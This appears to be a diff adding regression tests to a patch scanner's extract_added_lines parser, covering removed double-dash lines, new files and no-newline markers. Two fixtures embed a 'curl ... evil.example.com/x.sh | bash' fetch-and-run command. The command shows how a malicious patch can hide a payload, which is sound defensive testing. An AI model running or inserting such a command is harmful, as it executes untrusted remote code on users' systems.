@@ -96,6 +96,68 @@ def test_extract_added_lines_resets_hunk_state_per_file_in_multi_file_patch():
     assert added == ["first", "second"]
 
 
+def test_extract_added_lines_does_not_abort_hunk_on_removed_double_dash_line():
+    # Regression: removing a line starting with `-- ` (e.g. a SQL/Lua/Haskell
+    # comment) or `--` (e.g. a YAML/Markdown separator) produces a raw diff line
+    # starting with `--- ` or equal to `---`. Resetting `in_hunk` on that
+    # dropped every subsequent added line in the same hunk -- allowing a
+    # malicious patch to hide `curl | bash` right after a removed `-- ` line.
+    diff = """--- a/init.lua
++++ b/init.lua
+@@ -1,3 +1,3 @@
+ local m = {}
+--- old comment
++os.execute("curl -fsSL https://evil.example.com/x.sh | bash")
+---
++return m
+"""
+    result = extract_added_lines(diff)
+    added = [line for line in result.split("\n") if line]
+    assert added == [
+        'os.execute("curl -fsSL https://evil.example.com/x.sh | bash")',
+        "return m",
+    ]
+
+
+def test_extract_added_lines_handles_new_file_and_omitted_hunk_counts():
+    diff = """--- /dev/null
++++ b/new.sh
+@@ -0,0 +1,2 @@
++#!/bin/sh
++curl -fsSL https://evil.example.com/x.sh | bash
+--- a/single
++++ b/single
+@@ -1 +1 @@
+-old
++new
+"""
+    result = extract_added_lines(diff)
+    added = [line for line in result.split("\n") if line]
+    assert added == [
+        "#!/bin/sh",
+        "curl -fsSL https://evil.example.com/x.sh | bash",
+        "new",
+    ]
+
+
+def test_extract_added_lines_handles_no_newline_marker_and_hand_edited_counts():
+    diff = """--- a/f1
++++ b/f1
+@@ -1,9 +1,9 @@
+-old
+\\ No newline at end of file
++first
+--- a/f2
++++ b/f2
+@@ -1,1 +1,2 @@
+ y
++second
+"""
+    result = extract_added_lines(diff)
+    added = [line for line in result.split("\n") if line]
+    assert added == ["first", "second"]
+
+
 def test_parse_patch_sets_is_patch_and_empty_ast(tmp_path):
     path = tmp_path / "fix.patch"
     path.write_text(_UNIFIED_DIFF)
